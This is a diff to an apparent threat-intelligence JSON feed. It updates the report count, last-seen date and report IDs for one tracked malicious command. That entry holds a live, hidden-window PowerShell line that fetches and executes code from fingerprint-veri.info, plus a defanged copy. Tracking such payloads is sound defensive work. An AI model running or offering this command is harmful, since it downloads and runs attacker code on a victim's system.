@@ -680,9 +680,9 @@
   {
     "Pattern": "powershell -w h \"iex(irm \\'fingerprint-veri.info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
     "DistinctPayloadCount": 1,
-    "ReportCount": 7,
+    "ReportCount": 8,
     "FirstSeen": "2026-11-24T18:33:06.136000+00:00",
-    "LastSeen": "2026-11-30T21:24:02.295000+00:00",
+    "LastSeen": "2026-12-01T07:01:55.040000+00:00",
     "ReportIds": [
       "cmwv18snu0a6b0nmlpoa09xzd",
       "cmwwjla6o00hi0omls2saar36",
@@ -690,7 +690,8 @@
       "cmwxoht2w0fc80oml53cyksew",
       "cmwxzxe6v0fw30omliqif8ni7",
       "cmx23xm3o037u0oml286cojos",
-      "cmx3rzqcx07ye0omlhr73l324"
+      "cmx3rzqcx07ye0omlhr73l324",
+      "cmx4cmw0z0g5h0oml1lsv1muw"
     ],
     "PayloadExamples": [
       "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit"
